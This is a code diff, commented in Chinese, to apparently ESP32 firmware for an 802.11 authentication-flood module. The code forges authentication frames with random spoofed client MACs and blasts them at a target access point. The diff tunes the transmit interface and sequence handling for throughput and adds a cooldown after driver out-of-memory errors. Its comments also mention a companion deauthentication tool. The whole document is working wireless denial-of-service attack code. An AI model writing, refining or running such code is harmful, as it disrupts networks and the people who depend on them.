@@ -55,7 +55,7 @@ void mod_authflood_configure(const uint8_t bssid[6], uint8_t channel, uint8_t ba
     portEXIT_CRITICAL(&s_lock);
 }
 
-static void build_auth(uint8_t f[30], const uint8_t bssid[6], const uint8_t sa[6], uint16_t seq)
+static void build_auth(uint8_t f[30], const uint8_t bssid[6], const uint8_t sa[6])
 {
     memset(f, 0, 30);
     f[0] = 0xB0; /* management: authentication */
@@ -63,9 +63,6 @@ static void build_auth(uint8_t f[30], const uint8_t bssid[6], const uint8_t sa[6
     memcpy(&f[4], bssid, 6);  /* addr1 DA = AP */
     memcpy(&f[10], sa, 6);    /* addr2 SA = 随机客户端 MAC */
     memcpy(&f[16], bssid, 6); /* addr3 BSSID */
-    /* seq ctrl: fragment 0 | sequence(12bit) << 4（en_sys_seq=false 时由本帧自带） */
-    f[22] = (uint8_t)((seq << 4) & 0xff);
-    f[23] = (uint8_t)(seq >> 4);
     /* body: auth algorithm 0 (Open System), transaction seq 1, status 0 */
     f[24] = 0x00; f[25] = 0x00;
     f[26] = 0x01; f[27] = 0x00;
@@ -129,7 +126,6 @@ static void authflood_task(void *arg)
 
     uint8_t frame[30];
     uint8_t sa[6];
-    uint16_t seq = 0;
     const int64_t interval_us = (int64_t)interval * 1000LL;
     int64_t start_us = esp_timer_get_time();
     int64_t end_us = s_secs ? (start_us + (int64_t)s_secs * 1000000LL) : 0;
@@ -142,6 +138,7 @@ static void authflood_task(void *arg)
     int zero_rounds = 0;
     esp_err_t fatal_err = ESP_OK;
     uint32_t nomem_backoff_ms = 0;
+    bool had_nomem = false;
 
     while (!s_cancel && band_ok && (end_us == 0 || esp_timer_get_time() < end_us)) {
         int round_ok = 0;
@@ -152,14 +149,14 @@ static void authflood_task(void *arg)
              * 限制与 SA 数量无关，因此恢复每帧独立随机 MAC。 */
             esp_fill_random(sa, 6);
             sa[0] = (uint8_t)((sa[0] & 0xfe) | 0x02);
-            build_auth(frame, s_bssid, sa, seq);
-            seq = (uint16_t)((seq + 1) & 0x0fff);
+            build_auth(frame, s_bssid, sa);
             /*
-             * 实机 v0.11.x 用 WIFI_IF_AP + en_sys_seq=true 时，Auth 只有 ~47 帧就到 NO_MEM。
-             * 社区参考实现用 WIFI_IF_STA + 手动序号（en_sys_seq=false）发 Deauth/Auth；
-             * v0.12.1 试验：改用 STA 接口并由本帧自带序号，看能否绕开 AP 路径对伪造 SA Auth 的限流。
+             * v0.12.1 实机对比：WIFI_IF_STA + 手动序号(en_sys_seq=false) 与 v0.12.0 的
+             * WIFI_IF_AP + en_sys_seq=true 吞吐接近（2s 69-76 vs 70），且两者在 NO_MEM 后
+             * 3 秒内都会让紧随其后的 Deauth 继承 ESP_ERR_NO_MEM（21/179，等 3s 后恢复 200/0）。
+             * STA 变体没有明确收益，故恢复 AP 接口 + 系统序号，并在退出前加冷却（见下）。
              */
-            err = esp_wifi_80211_tx(WIFI_IF_STA, frame, sizeof(frame), false);
+            err = esp_wifi_80211_tx(WIFI_IF_AP, frame, sizeof(frame), true);
             if (err == ESP_OK) {
                 ok++;
                 round_ok++;
@@ -180,6 +177,7 @@ static void authflood_task(void *arg)
                      * 同时避免把 CPU/驱动接口耗在无意义的失败重试上。
                      */
                     round_nomem = true;
+                    had_nomem = true;
                     break;
                 }
             }
@@ -229,8 +227,6 @@ static void authflood_task(void *arg)
         delay_until_us(next_tx_us);
     }
 
-    (void)radio_core_restore_default_ap();
-
     stats_flush(&ok, &fail, &last_err);
     if (fatal_err != ESP_OK) {
         ESP_LOGE(TAG, "raw Auth TX rejected by driver (%s) - aborting instead of retry storm",
@@ -238,6 +234,21 @@ static void authflood_task(void *arg)
         printf("EVT:authflood.unsupported:{\"err\":\"%s\"}\n", esp_err_to_name(fatal_err));
     }
     stats_print();
+
+    /*
+     * NO_MEM 冷却（实机 v0.12.0/v0.12.1 发现）：Authflood 在 NO_MEM 结束后立刻跑
+     * Deauth（仍是同一套驱动 TX 资源）会得到 sent=21, failed=179（ESP_ERR_NO_MEM）；
+     * 空闲 3 秒后 Deauth 恢复 200/0。因此在还持有射频锁时等最多 3 秒让驱动回收资源，
+     * 再恢复 AP/释放锁，避免下一个工具“莫名失败”。stop 可提前打断等待。
+     */
+    if (had_nomem) {
+        for (int i = 0; i < 30 && !s_cancel; i++) {
+            vTaskDelay(pdMS_TO_TICKS(100));
+        }
+    }
+
+    (void)radio_core_restore_default_ap();
+
     bool cancelled = s_cancel;
     /* 先清本任务的退出状态，再释放 busy；旧任务不再在释放 busy 后写共享变量（防 stop/start 竞争） */
     portENTER_CRITICAL(&s_lock);
